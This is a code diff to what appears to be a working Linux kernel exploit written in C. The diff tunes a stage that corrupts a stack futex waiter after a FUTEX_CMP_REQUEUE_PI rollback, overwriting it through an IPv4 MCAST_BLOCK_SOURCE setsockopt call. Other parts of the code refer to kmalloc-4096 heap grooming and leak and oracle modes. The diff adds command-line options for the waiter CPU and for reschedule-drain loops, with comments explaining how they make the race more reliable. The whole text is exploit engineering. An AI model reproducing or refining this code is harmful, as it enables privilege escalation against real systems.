@@ -64,6 +64,8 @@ static int g_marker = 0;
 static int g_oracle = 0;
 static int g_oracle_mode = 0;  /* 1: phprio=0 (skip setprio) 2: setprio early-exit 3: chain early-exit (waiter prio==task prio) */
 static int g_trig_delay_ms = 0; /* delay in trigger thread after stamp before sched_setattr */
+static int g_s3_waiter_cpu = 2; /* waiter thread T CPU (default 2) */
+static int g_s3_drain_loops = 8; /* getpid drain loops before stamping */
 static int g_hold = 0;
 static int g_leak_cpu_set = 0;
 static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
@@ -594,7 +596,7 @@ static void s3_build_stamp(uint64_t lock) {
 
 static void *s3_waiter_fn(void *arg) {
     (void)arg;
-    pin_cpu(2);
+    pin_cpu(g_s3_waiter_cpu);
     int tid = (int)syscall(__NR_gettid);
     g_s3_t_tid = tid;
     int fd = socket(AF_INET, SOCK_DGRAM, 0);
@@ -617,9 +619,16 @@ static void *s3_waiter_fn(void *arg) {
     /* CMP_REQUEUE_PI rollback left this task's pi_blocked_on pointing at the
      * stack waiter W.  Stamp W via the IPv4 MCAST copy, then never syscall. */
     s3_touch_fpu();
-    syscall(__NR_sched_yield);
     s3_touch_fpu();
-    (void)syscall(__NR_getpid); /* drain pending TIF_NEED_RESCHED before stamping */
+    /* Drain pending TIF_NEED_RESCHED before stamping: sched_yield() transiently
+     * enters __schedule and on a busy CPU often leaves need_resched=1, so the
+     * setsockopt return path would __schedule and its frame would clobber W
+     * (the stamped waiter) before G's chain reads W->lock.  Repeated getpid
+     * drains need_resched (each return schedules if the flag is set). */
+    for (int i = 0; i < g_s3_drain_loops; i++) {
+        (void)syscall(__NR_getpid);
+        asm volatile("yield" ::: "memory");
+    }
     s3_build_stamp(g_s3_lock_addr);
     setsockopt(fd, 0 /*IPPROTO_IP*/, 43 /*MCAST_BLOCK_SOURCE*/, g_s3_stamp, 0x108);
     __atomic_store_n(&g_s3_stamped, 1, __ATOMIC_RELEASE);
@@ -1105,6 +1114,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--oracle")) g_oracle = 1;
         else if (!strcmp(argv[i], "--oracle-mode") && i + 1 < argc) g_oracle_mode = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--trig-delay") && i + 1 < argc) g_trig_delay_ms = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--waiter-cpu") && i + 1 < argc) g_s3_waiter_cpu = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--drain-loops") && i + 1 < argc) g_s3_drain_loops = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--prefill") && i + 1 < argc) g_prefill = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
